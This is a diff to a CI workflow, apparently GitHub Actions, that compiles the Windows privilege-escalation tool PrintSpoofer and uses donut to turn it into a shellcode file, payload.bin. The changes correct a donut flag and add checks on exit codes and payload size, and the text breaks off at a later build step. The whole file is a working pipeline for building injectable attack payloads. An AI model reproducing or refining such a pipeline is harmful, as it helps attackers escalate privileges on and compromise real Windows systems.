@@ -92,14 +92,18 @@ jobs:
           if (-not $d) { throw "donut.exe missing from archive" }
           Copy-Item $d.FullName .\donut.exe
           .\donut.exe -h 2>&1 | Select-Object -First 3
+          if ($LASTEXITCODE -ne 0) { throw "donut.exe unusable: $LASTEXITCODE" }
 
       - name: Make shellcode
         shell: pwsh
         run: |
           Copy-Item x64\Release\PrintSpoofer.exe .\pr.exe
-          .\donut.exe -a 2 -e 3 -b 2 -k -f 1 -o payload.bin pr.exe
+          .\donut.exe -a 2 -e 3 -b 2 -k 1 -f 1 -o payload.bin pr.exe
+          if ($LASTEXITCODE -ne 0) { throw "donut failed with $LASTEXITCODE" }
           if (-not (Test-Path payload.bin)) { throw "donut produced nothing" }
-          Get-Item payload.bin | Format-Table Name,Length
+          $len = (Get-Item payload.bin).Length
+          Write-Host "payload.bin: $len bytes"
+          if ($len -lt 1000) { throw "payload too small ($len)" }
 
       - uses: ilammy/msvc-dev-cmd@v1
         with:
